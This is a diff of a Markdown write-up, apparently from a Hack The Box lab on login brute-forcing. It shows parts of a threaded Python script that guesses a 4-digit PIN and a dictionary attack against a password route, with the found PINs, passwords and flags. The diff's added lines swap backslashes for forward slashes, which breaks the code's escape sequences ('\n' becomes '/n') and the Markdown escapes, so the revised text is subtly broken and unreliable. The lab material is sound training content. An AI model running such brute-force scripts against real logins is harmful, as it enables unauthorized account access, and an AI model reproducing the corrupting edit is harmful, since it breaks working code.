@@ -1,4 +1,4 @@
----
+﻿---
 icon: key
 ---
 
@@ -122,14 +122,14 @@ def try_pin(pin):
     with counter_lock:
         counter += 1
         if counter % 100 == 0:
-            print(f"[*] Progress: {counter}/10000 pins tested...", end="\r")
+            print(f"[*] Progress: {counter}/10000 pins tested...", end="/r")
 
     try:
         response = requests.get(url, timeout=5)
         if response.ok:
             data = response.json()
             if 'flag' in data:
-                print(f"\n\n[+] SUCCESS! Correct PIN found: {formatted_pin}")
+                print(f"/n/n[+] SUCCESS! Correct PIN found: {formatted_pin}")
                 print(f"[+] Flag: {data['flag']}")
                 return True
     except Exception:
@@ -148,15 +148,15 @@ def main():
                 executor.shutdown(wait=False, cancel_futures=True)
                 return
 
-    print("\n[-] Brute force finished. No flag found.")
+    print("/n[-] Brute force finished. No flag found.")
 
 if __name__ == "__main__":
     main()
 ```
 
-*   Starting brute force on 154.57.164.70:32663 using 50 threads... \[\*] Progress: 4600/10000 pins tested...
+*   Starting brute force on 154.57.164.70:32663 using 50 threads... /[/*] Progress: 4600/10000 pins tested...
 
-    \[+] SUCCESS! Correct PIN found: 4644 \[+] Flag: HTB{Brut3\_F0rc3\_1s\_P0w3rfu1}
+    /[+] SUCCESS! Correct PIN found: 4644 /[+] Flag: HTB{Brut3/_F0rc3/_1s/_P0w3rfu1}
 
 </details>
 
@@ -218,7 +218,7 @@ Here is a table of some of the more useful wordlists for login brute-forcing:
 
 To follow along, start the target system via the question section at the bottom of the page.
 
-The instance application creates a route (\`/dictionary\`) that handles POST requests. It expects a \`password\` parameter in the request's form data. Upon receiving a request, it compares the submitted password against the expected value. If there's a match, it responds with a JSON object containing a success message and the flag. Otherwise, it returns an error message with a 401 status code (Unauthorized).
+The instance application creates a route (/`/dictionary/`) that handles POST requests. It expects a /`password/` parameter in the request's form data. Upon receiving a request, it compares the submitted password against the expected value. If there's a match, it responds with a JSON object containing a success message and the flag. Otherwise, it returns an error message with a 401 status code (Unauthorized).
 
 Copy and paste this Python script below as `dictionary-solver.py` onto your machine. You only need to modify the IP and port variables to match your target system information.
 
@@ -294,7 +294,7 @@ for password in passwords:
         break
 ```
 
-* ......Attempted password: zxcvbn Attempted password: tomcat Attempted password: golf Attempted password: bond007 Attempted password: bear Attempted password: tiger Attempted password: doctor Attempted password: gateway Correct password found: gateway Flag: HTB{Brut3\_F0rc3\_M4st3r}
+* ......Attempted password: zxcvbn Attempted password: tomcat Attempted password: golf Attempted password: bond007 Attempted password: bear Attempted password: tiger Attempted password: doctor Attempted password: gateway Correct password found: gateway Flag: HTB{Brut3/_F0rc3/_M4st3r}
 
 </details>
 
